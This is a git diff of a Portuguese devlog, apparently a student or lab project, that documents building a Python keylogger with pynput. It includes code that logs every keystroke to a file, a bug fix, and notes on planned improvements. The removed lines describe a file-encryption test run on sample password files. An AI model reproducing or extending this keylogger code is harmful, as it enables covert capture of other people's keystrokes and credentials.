@@ -24,7 +24,7 @@ IGNORED_KEYS = {
 ```
 
 - Execução principal:
-*Caso teclas normais (letras, números e simbolos)
+* Caso teclas normais (letras, números e simbolos)
 ```python
 def on_press(key):
     try:
@@ -32,7 +32,7 @@ def on_press(key):
         with open("keylog.txt", "a", encoding="utf-8") as f:
             f.write(key.char)
 ```
-*Tratando teclas especiais
+* Tratando teclas especiais
 ```python
     except AttributeError:
         with open("keylog.txt", "a", encoding="utf-8") as f:
@@ -52,34 +52,22 @@ def on_press(key):
                 f.write(f"[{key}]")
 ```
 
-*Mantém o código rodando:
+* Mantém o código rodando:
 ```python
-    with keyboard.Listener(on_press=on_press) as listener:
-        listener.join()
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
 ```
 
 
-## [04/12 - 14:35] - Rodando os testes
-Depois de ajustes no código e instalação do pacote `cryptography`, o script executou com sucesso, criptografando ambos os arquivos `.txt` na pasta `test_files`.
+## [04/12 - 15:10] - Tentando rodar o keylogger
 
-**senhas.txt** — antes do script:
-```
-senha1: Salamaleykum_3503
-senha2: Estoycomfome270103@
-```
+- Instalei a biblioteca `pynput`, já estava instalada e sem erros de importação
+- Executei o script, nenhuma exceção foi lançada
+- Resultado: o script parece simplesmente não rodar. Nenhum erro ou bug foi encontrado
 
-**senhas.txt** — após o script:
-```
-gAAAAABrEvwU1kKfUx7ZUGKErz0qTHgH14kqn0AZ9AD33z9GLEK_dyEpE1_iKChcANG2abC0QGJN7Dta1-M0YTV8Dk4ANVXb2g7A_XnWmzYaA5nsPHSnEDp5tDQhmZU1UI6BZmb3-w9q-OpD5uVmnurycB5Sxq9wVw==
-```
+- Correção: existia um pequeno erro de logica no código que não permitia o listener executar (estava dentro da função `on_press`). Após a correção, o teste foi um sucesso e as teclas foram registradas corretamente.
 
-**topsecrets.txt** — antes do script
-```
-Jucelino Wolfgang Asmodeus
-168.054.973-33
-```
-
-**topsecrets.txt** — após do script
-```
-gAAAAABrEvwU6QKwGfScjcw4oJkQmrToBL0uifyer-whpQwiSpRj6nBlAeB1ITak-ylJMSNU_Qv7Y8FrvAnZzOdXgJB6vLGiUzW9nCSS8hhjkI9YYCX4reM1lBEr79Q1PtaYNMF-XJ7H
-```
+### Pontos em aberto / possiveis melhorias futuras
+- [ ] Acentos são registrados como caracteres separados ao invés de compostos
+- [ ] Backspace apenas insere um espaço, não remove o caractere anterior no log
+- [ ] Avaliar tratamento de outras teclas especiais (F1-F12, setas, etc.)
